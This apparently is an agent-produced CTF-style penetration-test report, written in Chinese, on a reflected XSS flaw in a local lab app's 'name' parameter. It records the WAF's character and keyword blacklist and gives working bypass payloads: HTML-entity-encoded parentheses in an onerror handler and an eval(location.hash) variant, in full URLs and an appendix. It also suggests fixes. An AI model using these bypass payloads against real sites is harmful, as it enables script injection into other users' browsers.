@@ -1,0 +1,155 @@
+# XSS 渗透测试执行报告
+
+## 1. 任务概述
+
+### 1.1 目标与范围
+- **目标地址**: http://127.0.0.1:32808/
+- **测试目标**: 对目标执行跨站脚本(XSS)渗透测试，触发包含大写字符串 'XSS' 的弹窗(如 alert('XSS'))，并提取 flag。
+- **测试范围**: 目标站点所有已发现 URL 与静态资源路径，包括动态端点参数反射验证、CSS 资源语义分析、Payload 构造与 WAF 绕过、浏览器弹窗触发与 flag 提取。
+
+### 1.2 执行计划
+任务按以下阶段推进：
+1. **动态端点参数反射验证** (1-1): 对 /、/page、/page/ 进行参数反射测试。
+2. **XSS 相关 CSS 资源语义分析** (1-2): 审查含 'xss' 关键字的 CSS 文件。
+3. **其余静态资源完整性验证** (1-3): 验证非 XSS 静态资源的可访问性与引用关系。
+4. **XSS Payload 构造与弹窗触发验证** (1-4): 构造绕过 WAF 的 Payload 并尝试触发弹窗。
+5. **漏洞证据汇总与风险记录输出** (1-5): 输出结构化风险记录。
+
+---
+
+## 2. 执行过程与结果
+
+### 2.1 动态端点参数反射验证 (Task 1-1)
+
+#### 2.1.1 根路径参数反射测试 (1-1-1)
+- **测试对象**: http://127.0.0.1:32808/
+- **测试参数**: test, q, search, id, name, input (共 6 个)
+- **结果**: 所有请求均返回 HTTP 200，响应体固定 1090 字节，内容为静态 HTML 模板(Dalgona Challenges 登录页)。响应体中未出现任何输入参数值或 'XSS' 字符串。
+- **结论**: 根路径不存在 GET 参数反射点，该攻击面已排除。
+
+#### 2.1.2 /page 端点参数反射测试 (1-1-2)
+- **测试对象**: http://127.0.0.1:32808/page 及 /page/
+- **关键发现**:
+  - `/page?name=XSS` 返回 HTTP 200 (899 bytes)，响应体中出现 `<img src="XSS">`，参数值未编码直接嵌入 HTML 属性。确认为高置信度反射型 XSS 注入点。
+  - `/page/` (带尾斜杠) 所有参数请求均返回 404，无有效端点。
+  - `/page?q=XSS` 与 `/page?id=XSS` 触发 500 错误，非直接注入点。
+  - 其余参数(input, search, test)返回 200 但响应体不含输入值。
+- **结论**: `name` 参数为唯一有效反射点，回显位置在 img 标签 src 属性内。
+
+### 2.2 XSS 相关 CSS 资源语义分析 (Task 1-2)
+
+#### 2.2.1 xss20.css 内容审查 (1-2-1)
+- **URL**: http://127.0.0.1:32808/page/static/css/xss/xss20.css
+- **结果**: HTTP 404 (232 bytes)，文件不存在。
+- **结论**: 无可利用价值，排除作为 XSS 注入载体。
+
+#### 2.2.2 index.css 内容审查 (1-2-2)
+- **URL**: http://127.0.0.1:32808/static/css/xss/index.css
+- **结果**: HTTP 200，Content-Type text/css，大小 1000 字节。内容为纯 CSS 样式规则，未包含 script 标签、事件处理器、expression()、behavior 或动态加载指令。
+- **结论**: 纯静态样式文件，无可执行上下文或隐藏测试接口。
+
+### 2.3 其余静态资源完整性验证 (Task 1-3)
+
+#### 2.3.1 /page/static 下非 XSS 资源验证 (1-3-1)
+- **测试范围**: 14 个路径(含 assets、css、img 子目录及具体文件)
+- **结果**: 全部返回 HTTP 404，响应体 232 字节标准 Werkzeug 错误页。
+- **结论**: /page/static/* 为无效静态资源挂载点，无可用攻击面。
+
+#### 2.3.2 /static 下非 XSS 资源验证 (1-3-2)
+- **测试范围**: 14 个路径
+- **结果**:
+  - 目录类路径(/static, /static/assets, /static/css, /static/img 等)均返回 404。
+  - 具体文件正常可达: /static/assets/fav-icon.png (200, image/x-icon), /static/css/style.css (200, text/css, 2110B), /static/img/logo5_white.png (200, image/png, 346KB), /static/img/cookies/new_star.png (200, image/png, 3.9MB)。
+  - 所有响应 Content-Type 与文件扩展名一致，未发现 HTML 伪装或隐藏入口。
+- **结论**: /static 分支无异常攻击面，静态资源结构清晰。
+
+### 2.4 XSS Payload 构造与弹窗触发验证 (Task 1-4)
+
+#### 2.4.1 基础反射型 XSS Payload 测试 (1-4-1)
+- **WAF 过滤规则识别**:
+  - 字符级黑名单: `<`, `(`, `)`, 反引号(`)
+  - 关键字黑名单: throw, javascript
+  - confirm 触发 500 错误; POST 方法返回 405
+- **绕过策略验证**:
+  - HTML 实体编码绕过成功: Payload `%22%20onerror%3Dalert%26%2340%3B%27XSS%27%26%2341%3B%20autofocus%3D%22` 在响应中原样回显为 `<img src="" onerror=alert&#40;'XSS'&#41; autofocus="">` (HTTP 200, 938B)。
+  - eval+location.hash 组合绕过验证通过: `onerror=eval&#40;location.hash.slice&#40;1&#41;&#41;` 完整注入 DOM，URL fragment 中的 `alert('XSS')` 未被服务端过滤。
+  - prompt/eval/document.write 等函数名配合 HTML 实体括号均未被拦截。
+- **Flag 搜索**: 静态响应体中未直接包含 flag 字符串。
+- **结论**: XSS 漏洞已确认，HTML 实体编码 + eval/location.hash 为有效绕过路径。flag 需通过浏览器运行时执行 JS 后动态获取。
+
+#### 2.4.2 浏览器 XSS 弹窗触发与 Flag 提取 (1-4-2)
+- **浏览器自动化尝试**:
+  - use_browser 工具: 返回 "No Chrome/Chromium browser found"。
+  - apt/snap 安装 Chromium: 权限拒绝(PERMISSION DENIED)。
+  - pip/selenium/playwright 安装: 失败(pip 不可用或包缺失)。
+  - Firefox + Geckodriver + Selenium: Geckodriver 下载成功，但 selenium 模块安装失败。
+  - Firefox + Marionette 直连: 连接超时。
+- **静态响应深度分析**:
+  - 无外部 JS 文件加载(仅 CSS)。
+  - 无内联 `<script>` 标签。
+  - 无 Set-Cookie 头。
+  - 自定义 Cookie 请求测试无 flag 回显。
+- **结论**: XSS 利用链完整验证至 DOM 注入层，但当前环境缺乏可用浏览器引擎，无法完成弹窗触发与 flag 提取的最终闭环。flag 仅在浏览器运行时 alert 弹窗中呈现。
+
+### 2.5 漏洞证据汇总与风险记录输出 (Task 1-5)
+- 已使用 cybersecurity-risk 工具输出 `/page?name=` 反射型 XSS 漏洞的结构化风险记录:
+  - **严重度**: HIGH
+  - **类型**: xss
+  - **触发 Payload**: `%22%20onerror%3Dalert%26%2340%3B%27XSS%27%26%2341%3B%20autofocus%3D%22`
+  - **响应回显**: `<img src="" onerror=alert&#40;'XSS'&#41; autofocus="">`
+  - **WAF 绕过方式**: HTML 实体编码 `&#40;` / `&#41;` 替代括号
+
+---
+
+## 3. 关键发现汇总
+
+| 编号 | 发现项 | 严重度 | 状态 |
+|------|--------|--------|------|
+| 1 | /page?name= 反射型 XSS | HIGH | 已确认，Payload 绕过 WAF 成功 |
+| 2 | WAF 过滤规则: <, (), `, throw, javascript | INFO | 已识别，HTML 实体编码可绕过 |
+| 3 /page/static/* 路径无效 | LOW | 已排除 |
+| 4 | /static/css/xss/index.css 纯静态 | LOW | 已排除 |
+| 5 | Flag 仅在浏览器 alert 弹窗中呈现 | INFO | 待浏览器环境验证 |
+
+---
+
+## 4. 结论与建议
+
+### 4.1 总体结论
+- 目标站点 http://127.0.0.1:32808/page 存在反射型 XSS 漏洞，注入点为 `name` GET 参数。
+- 服务端部署了字符级与关键字级 WAF，但可通过 HTML 实体编码(`&#40;` `&#41;`)成功绕过。
+- XSS 利用链已在 HTTP 响应层面完整验证，Payload 可正确注入 DOM 并在浏览器解析时执行 `alert('XSS')`。
+- Flag 提取未完成: 静态响应中不包含 flag，flag 通过浏览器运行时 alert 弹窗动态呈现。当前测试环境缺乏可用浏览器引擎(Chrome/Selenium/Playwright/Firefox Marionette 均不可用)，无法自动化完成最终闭环。
+
+### 4.2 修复建议
+1. 对 `name` 参数实施上下文相关的输出编码(HTML 属性编码)，而非依赖 WAF 黑名单过滤。
+2. 启用 Content-Security-Policy 响应头，限制内联脚本执行。
+3. 将 X-XSS-Protection 设置为 `1; mode=block` 或移除(现代浏览器已弃用该头)。
+4. 对 500 错误页面进行统一处理，避免泄露后端框架信息(Werkzeug/Python 2.7)。
+
+### 4.3 后续行动
+- 在预装 Chromium 的环境中直接访问以下 URL 完成 flag 提取:
+  `http://127.0.0.1:32808/page?name=%22%20onerror%3Dalert%26%2340%3B%27XSS%27%26%2341%3B%20autofocus%3D%22`
+- 或使用 eval+location.hash 变体:
+  `http://127.0.0.1:32808/page?name=%22%20onerror%3Deval%26%2340%3Blocation.hash.slice%26%2340%3B1%26%2341%3B%26%2341%3B%20autofocus%3D%22#alert('XSS')`
+
+---
+
+## 5. 附录
+
+### 5.1 有效 Payload 清单
+1. **基础 onerror 绕过**:
+   - URL 编码: `%22%20onerror%3Dalert%26%2340%3B%27XSS%27%26%2341%3B%20autofocus%3D%22`
+   - 解码后: `" onerror=alert&#40;'XSS'&#41; autofocus="`
+   - 响应回显: `<img src="" onerror=alert&#40;'XSS'&#41; autofocus="">`
+
+2. **eval + location.hash 绕过**:
+   - URL 编码: `%22%20onerror%3Deval%26%2340%3Blocation.hash.slice%26%2340%3B1%26%2341%3B%26%2341%3B%20autofocus%3D%22#alert('XSS')`
+   - 解码后: `" onerror=eval&#40;location.hash.slice&#40;1&#41;&#41; autofocus="`
+
+### 5.2 参考文件索引
+- Task 1-1-1 结果摘要: task_1-1-1_root_path_reflection/task_1_1_1_root_path_reflection_result_summary.txt
+- Task 1-1-2 结果摘要: task_1-1-2_page_endpoint_reflection/task_1_1_2_page_endpoint_reflection_result_summary.txt
+- Task 1-4-1 结果摘要: task_1-4-1_basic_reflected_xss/task_1_4_1_basic_reflected_xss_result_summary.txt
+- Task 1-4-2 结果摘要: task_1-4-2_浏览器xss弹窗触发与flag提取/task_1_4_2_浏览器xss弹窗触发与flag提取_result_summary.txt
+- Task 1-5 风险记录: task_1-5_vulnerability_summary_risk_output/task_1_5_vulnerability_summary_risk_output_result_summary.txt
